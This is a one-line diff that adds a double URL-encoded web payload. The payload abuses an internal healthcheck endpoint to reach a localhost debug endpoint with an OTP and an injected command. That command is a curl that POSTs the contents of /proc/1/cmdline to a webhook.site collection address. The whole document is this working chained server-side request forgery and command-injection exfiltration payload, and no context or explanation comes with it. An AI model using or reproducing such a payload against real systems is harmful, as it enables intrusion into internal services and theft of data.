@@ -1,0 +1,1 @@
+http://internal:8080/healthcheck?check=http%3A%2F%2Flocalhost%3A8080%2Fdebug%3Fotp%3Dmyotp%26cmd%3Dcurl%2520-X%2520POST%2520--data-binary%2520%2540%252Fproc%252F1%252Fcmdline%2520https%253A%252F%252Fwebhook.site%252F450b72a1-eb63-49d6-9588-bb0c17892fff
